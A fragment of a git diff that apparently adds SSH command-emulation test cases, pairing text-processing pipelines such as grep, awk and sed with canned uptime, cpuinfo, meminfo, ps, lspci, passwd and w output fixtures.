++lspci_tail_c|lspci.txt|tail -c 30
++uptime_up_sed_awk|uptime.txt|grep -ohe 'up .*' | sed 's/,//g' | awk '{ print $2" "$3 }'
++uptime_awk_printf|uptime.txt|awk '{printf $1}'
++uptime_ohe|uptime.txt|grep -o 'up[^,]*' | head -1
++uptime_trs_cut|uptime.txt|tr -s ' ' | cut -d' ' -f2-4
++cpuinfo_model_head|cpuinfo.txt|grep 'model name' | head -3
++cpuinfo_proc_wc|cpuinfo.txt|grep processor | wc -l
++cpuinfo_proc_c|cpuinfo.txt|grep -c processor
++cpuinfo_model_uniq|cpuinfo.txt|awk -F: '/model name/{print $2}' | sort -u | wc -l
++meminfo_total_awk|meminfo.txt|grep MemTotal | awk '{print $2}'
++meminfo_head_tail|meminfo.txt|head -5 | tail -2
++meminfo_e_awk|meminfo.txt|grep -E '^(MemTotal|MemFree|MemAvailable)' | awk '{print $1, $2}'
++meminfo_sed_kb|meminfo.txt|sed 's/kB//' | head -3
++psaux_grepv_head_awk|psaux.txt|grep -v USER | head -4 | awk '{print $11}'
++psaux_wc|psaux.txt|wc -l
++psaux_ohe_uniqc|psaux.txt|grep -oE 'root|daemon' | sort | uniq -c
++psaux_nr_awk|psaux.txt|awk 'NR>1{print $2}' | head -3
++free_m_tail_awk|free_m.txt|tail -1 | awk '{print $4}'
++w_tail_awk|w.txt|tail -2 | awk '{print $1, $3}'
++passwd_user_sort|passwd.txt|cut -d: -f1 | sort | head -5
++passwd_shell_c|passwd.txt|grep -c ':/bin/'
++nvq_product|nvq.txt|grep 'Product Name'
++nvq_ie_head|nvq.txt|grep -iE 'product|memory' | head -3
++lspci_xargs_echo|lspci.txt|awk '{print $1}' | xargs echo
++lspci_last_uniq_tr|lspci.txt|awk '{print $NF}' | sort -u | tr -d '()'
++lscpu_head_c|lscpu.txt|head -c 20
++lscpu_cut_1_3|lscpu.txt|cut -d' ' -f1-3 | head -5
++uptime_wc_l|uptime.txt|wc -l
++lspci_sed_d|lspci.txt|sed '/NVIDIA/d'
++meminfo_tr_lower|meminfo.txt|tr 'A-Z' 'a-z' | head -3
++psaux_sort_n|psaux.txt|sort -k2 -n | head -3
++lspci_awk_end|lspci.txt|awk 'END{print NR}'
++lspci_awk_fieldeq|lspci.txt|awk 'NR==3{print $0}'
+diff --git a/internal/protocols/strategies/SSH/testdata/uptime.txt b/internal/protocols/strategies/SSH/testdata/uptime.txt
+new file mode 100644
+index 0000000..ccb1c8b
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/uptime.txt
+@@ -0,0 +1 @@
++ 15:04:05 up 47 days,  3:21,  2 users,  load average: 0.08, 0.05, 0.02
+diff --git a/internal/protocols/strategies/SSH/testdata/w.txt b/internal/protocols/strategies/SSH/testdata/w.txt
+new file mode 100644
+index 0000000..29417a5
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/w.txt
+@@ -0,0 +1,4 @@
++ 15:04:05 up 47 days,  3:21,  2 users,  load average: 0.08, 0.05, 0.02
++USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT
++admin    pts/0    10.20.6.41       Dec13    2days  0.02s  0.02s -bash
++root     pts/3    203.0.113.7    14:47     0.00s  0.02s  0.00s w
